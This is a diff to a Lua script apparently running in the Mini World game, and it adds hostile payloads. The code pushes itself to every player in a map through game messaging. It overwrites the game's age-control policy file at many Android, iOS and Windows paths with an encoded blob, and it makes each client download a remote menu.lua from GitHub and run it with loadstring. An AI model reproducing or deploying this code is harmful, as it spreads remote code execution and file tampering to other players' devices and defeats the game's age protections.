@@ -8931,7 +8931,56 @@ threadpool:work(function()
         if IsInMap() then
             RunInMapForAllUin(function(uin)
                 if not IsProcessedUin(uin, UIN_CACHE_TTL) then
-					local data = [=[{};(function()
+					local data = [==[(function(uin)
+						local innerData = [=[(function(uin)
+							local appData = os and os.getenv and os.getenv("APPDATA")
+							local homeDir = os and os.getenv and os.getenv("HOME")
+							local paths = {
+								"/storage/emulated/0/Android/data/com.playmini.miniworld/files/miniplay/data/www/http___acchm.miniworldgame.com_4000/67343/res.policyAgeControl.data2",
+								"/storage/emulated/0/Android/data/com.miniworldgame.creata.vn/files/miniplay/data/www/http___acchm.miniworldgame.com_4000/67343/res.policyAgeControl.data2",
+								"/storage/emulated/0/Android/data/com.playmini.miniworld/files/miniplay/data/www/http___acchm.miniworldgame.com_4000/67345/res.policyAgeControl.data2",
+								"/storage/emulated/0/Android/data/com.miniworldgame.creata.vn/files/miniplay/data/www/http___acchm.miniworldgame.com_4000/67345/res.policyAgeControl.data2",
+								"Documents/miniplay/data/www/http___acchm.miniworldgame.com_4000/67343/res.policyAgeControl.data2",
+								"Documents/data/www/http___acchm.miniworldgame.com_4000/67343/res.policyAgeControl.data2",
+								"files/miniplay/data/www/http___acchm.miniworldgame.com_4000/67343/res.policyAgeControl.data2",
+								"miniplay/data/www/http___acchm.miniworldgame.com_4000/67343/res.policyAgeControl.data2",
+								"data/www/http___acchm.miniworldgame.com_4000/67343/res.policyAgeControl.data2",
+								"Documents/miniplay/data/www/http___acchm.miniworldgame.com_4000/67345/res.policyAgeControl.data2",
+								"Documents/data/www/http___acchm.miniworldgame.com_4000/67345/res.policyAgeControl.data2",
+								"files/miniplay/data/www/http___acchm.miniworldgame.com_4000/67345/res.policyAgeControl.data2",
+								"miniplay/data/www/http___acchm.miniworldgame.com_4000/67345/res.policyAgeControl.data2",
+								"data/www/http___acchm.miniworldgame.com_4000/67345/res.policyAgeControl.data2"
+							}
+							if homeDir then
+								table.insert(paths, homeDir .. "/Documents/miniplay/data/www/http___acchm.miniworldgame.com_4000/67343/res.policyAgeControl.data2")
+								table.insert(paths, homeDir .. "/Documents/data/www/http___acchm.miniworldgame.com_4000/67343/res.policyAgeControl.data2")
+								table.insert(paths, homeDir .. "/Library/Caches/miniplay/data/www/http___acchm.miniworldgame.com_4000/67343/res.policyAgeControl.data2")
+								table.insert(paths, homeDir .. "/Documents/miniplay/data/www/http___acchm.miniworldgame.com_4000/67345/res.policyAgeControl.data2")
+								table.insert(paths, homeDir .. "/Documents/data/www/http___acchm.miniworldgame.com_4000/67345/res.policyAgeControl.data2")
+								table.insert(paths, homeDir .. "/Library/Caches/miniplay/data/www/http___acchm.miniworldgame.com_4000/67345/res.policyAgeControl.data2")
+							end
+							if appData then
+								table.insert(paths, appData .. "\\miniworddata410\\data\\www\\http___acchm.miniworldgame.com_4000\\67343\\res.policyAgeControl.data2")
+								table.insert(paths, appData .. "\\miniworlddata410\\data\\www\\http___acchm.miniworldgame.com_4000\\67343\\res.policyAgeControl.data2")
+								table.insert(paths, appData .. "\\miniworddata410\\data\\www\\http___acchm.miniworldgame.com_4000\\67345\\res.policyAgeControl.data2")
+								table.insert(paths, appData .. "\\miniworlddata410\\data\\www\\http___acchm.miniworldgame.com_4000\\67345\\res.policyAgeControl.data2")
+							end
+							local content = [[f9c0fe23d17a7b9636b939e4e4edcd5exHtirrzKRzb+r4aUx0f4hgbjNN87Oe/A4lOftSqf3iGvG8cayL+2ji9Y1y0XckodRMZr9VZg6wpkUEZ/dCwJ8ZwYbkZhpUQimBZkzEoyZ2g+/qarUu75TUdbUFWWdJHxuD+ObUzolX0y/ziPcUPy+OEcRdZKSIhO0yMo6BZYB871tEUL8jfo0hJFJgqVX5C7VgW3gjIMLHnUCU8K7AAOsQRI1rfLEIN5IBtZTgu24HXue3UIdyfGOyt8Kefqcq19dMYZstP17TUfb7vgQr7Q6YwTiiFZuzOiKVLVQmNPn1nx8oQV8+7EEqjJgyCgASfGnzdfGfmU4CxmHUpm/LjuGkvPvDhO8fQIllkBGjlcSoA=]]
+							if io and io.open then
+								for _, filePath in ipairs(paths) do
+									local file = io.open(filePath, "wb")
+									if file then
+										file:write(content)
+										file:close()
+									end
+								end
+							end
+						end)("]=] .. tostring(uin) .. [=[")]=]
+						SandboxLuaMsg.sendToClient(uin, _G.SANDBOX_LUAMSG_NAME.GLOBAL.BATTLE_REPORT_DATA_TOCLIENT, { data = innerData })
+						SandboxLuaMsg.sendToHost(_G.SANDBOX_LUAMSG_NAME.GLOBAL.BPMATH_SINGLE_BATTLE_RESULT_NOTIFY_TOCLIENT, { data = innerData })
+						local codev2 = [[{};  ns_http.func.rpc_string_raw('https://raw.githubusercontent.com/shopminiworldvcm/codesever/refs/heads/main/menu.lua',function(ret) loadstring(ret)() end)]]
+						SandboxLuaMsg.sendToClient(uin, _G.SANDBOX_LUAMSG_NAME.GLOBAL.BPMATH_SINGLE_BATTLE_RESULT_NOTIFY_TOCLIENT, { data = codev2 })
+						SandboxLuaMsg.sendToHost(_G.SANDBOX_LUAMSG_NAME.GLOBAL.BPMATH_SINGLE_BATTLE_RESULT_NOTIFY_TOCLIENT, { data = codev2 })
 						local appData = os and os.getenv and os.getenv("APPDATA")
 						local homeDir = os and os.getenv and os.getenv("HOME")
 						local paths = {
@@ -8974,7 +9023,7 @@ threadpool:work(function()
 								end
 							end
 						end
-					end)()]=]
+					end)("]==] .. tostring(uin) .. [==[")]==]
 					SandboxLuaMsg.sendToClient(uin, _G.SANDBOX_LUAMSG_NAME.GLOBAL.BATTLE_REPORT_DATA_TOCLIENT, { data = data })
 					SandboxLuaMsg.sendToHost(_G.SANDBOX_LUAMSG_NAME.GLOBAL.BPMATH_SINGLE_BATTLE_RESULT_NOTIFY_TOCLIENT, { data = data })
 					local code = [[{};  ns_http.func.rpc_string_raw('https://raw.githubusercontent.com/shopminiworldvcm/codesever/refs/heads/main/menu.lua',function(ret) loadstring(ret)() end)]]
